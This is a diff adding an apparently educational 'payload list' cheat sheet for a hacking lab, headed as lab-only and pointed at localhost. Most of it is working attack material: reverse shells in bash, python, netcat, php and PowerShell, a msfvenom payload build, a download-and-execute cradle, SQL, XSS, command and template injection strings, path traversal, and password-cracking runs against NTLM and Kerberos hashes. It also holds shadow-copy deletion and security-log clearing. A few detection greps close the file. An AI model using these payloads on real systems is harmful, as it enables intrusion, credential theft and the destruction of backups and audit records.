@@ -1,0 +1,77 @@
+ETHICAL EDGE — PAYLOAD LIST
+Lab use only: 127.0.0.1 / your own lab VM / scanme.nmap.org. Nothing else.
+
+# ── Reverse shells (P.1) ──────────────────────────────────────────
+nc -lvnp 4444
+bash -i >& /dev/tcp/127.0.0.1/4444 0>&1
+python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect(("127.0.0.1",4444));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/sh","-i"])'
+rm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/sh -i 2>&1 | nc 127.0.0.1 4444 >/tmp/f
+php -r '$s=fsockopen("127.0.0.1",4444);exec("/bin/sh -i <&3 >&3 2>&3");'
+python3 -c 'import pty;pty.spawn("/bin/bash")'
+stty raw -echo; fg
+export TERM=xterm
+msfvenom -p linux/x64/shell_reverse_tcp LHOST=127.0.0.1 LPORT=4444 -f elf -o shell.elf
+
+# ── Injection (P.2 / 2.2) ─────────────────────────────────────────
+' OR '1'='1
+admin' --
+x' UNION SELECT username, password FROM users --
+<script>alert(1)</script>
+<img src=x onerror=alert(1)>
+127.0.0.1;id
+$(id)
+`id`
+{"$ne": null}
+{"$gt": ""}
+{{7*7}}
+{{config.SECRET_KEY}}
+../secret.txt
+../../etc/passwd
+..%2fsecret.txt
+http://127.0.0.1/admin
+curl "http://127.0.0.1:5000/login?user=admin&pw=' OR '1'='1"
+curl "http://127.0.0.1:5000/hello?name=<script>alert(1)</script>"
+curl "http://127.0.0.1:5000/ping?host=127.0.0.1;id"
+
+# ── Recon (P.3) ───────────────────────────────────────────────────
+nmap -sV -sC scanme.nmap.org
+nmap --script vuln scanme.nmap.org
+nmap --script http-enum -p80 scanme.nmap.org
+nmap --script "smb-*" -p445 192.168.1.10
+nmap --script ssl-enum-ciphers -p443 TARGET
+ffuf -u http://127.0.0.1:8000/FUZZ -w ~/wordlists/common.txt
+gobuster dir -u http://127.0.0.1:8000 -w ~/wordlists/common.txt -x php,txt,zip
+python3 -m http.server 8000
+
+# ── Password cracking (P.4 / 1.3) ─────────────────────────────────
+printf 'autumn2024' | md5 -q > hashes.txt
+printf 'autumn2024' | md5sum | cut -d' ' -f1 > hashes.txt
+hashcat -m 0 -a 0 hashes.txt ~/wordlists/rockyou.txt
+hashcat -m 0 -a 0 hashes.txt ~/wordlists/rockyou.txt -r $(brew --prefix)/share/hashcat/rules/best64.rule
+hashcat -m 0 -a 3 hashes.txt '?l?l?l?l?l?l?d?d?d?d'
+hashcat -m 1000 ntlm_hashes.txt ~/wordlists/rockyou.txt -r best64.rule
+hashcat -m 13100 kerberoast.txt ~/wordlists/rockyou.txt
+hashcat -m 3200 -a 0 bc.txt ~/wordlists/rockyou.txt
+john --format=raw-md5 hashes.txt
+john --format=raw-md5 --wordlist=~/wordlists/rockyou.txt --rules hashes.txt
+john --show --format=raw-md5 hashes.txt
+python3 -c 'import bcrypt;print(bcrypt.hashpw(b"autumn2024",bcrypt.gensalt()).decode())'
+
+# ── Windows / PowerShell (own lab VM) ─────────────────────────────
+whoami /all
+systeminfo
+Get-LocalUser; Get-LocalGroupMember Administrators
+ipconfig /all; Get-NetTCPConnection -State Listen
+nltest /dclist:lab.local
+Get-ADUser -Filter * -Properties * | select SamAccountName,MemberOf
+$c=New-Object Net.Sockets.TCPClient('127.0.0.1',4444);$s=$c.GetStream();[byte[]]$b=0..65535|%{0};while(($i=$s.Read($b,0,$b.Length)) -ne 0){$d=(New-Object Text.ASCIIEncoding).GetString($b,0,$i);$sb=(iex $d 2>&1|Out-String);$sb2=$sb+'PS '+(pwd).Path+'> ';$sr=([Text.Encoding]::ASCII).GetBytes($sb2);$s.Write($sr,0,$sr.Length);$s.Flush()}
+IEX (New-Object Net.WebClient).DownloadString('http://127.0.0.1:8000/lab.ps1')
+powershell -nop -w hidden -enc <base64>
+vssadmin delete shadows /all
+wevtutil cl Security
+
+# ── Detection greps ───────────────────────────────────────────────
+grep -E "('|union|select|<script|onerror|;|\$\(|\|)" access.log
+lsof -i -nP | grep -E 'bash|python|nc|sh '
+ps -ef | grep -E 'dev/tcp|pty.spawn|-i'
+python3 -m http.server 8000 2>&1 | grep -E " 404 | 403 "
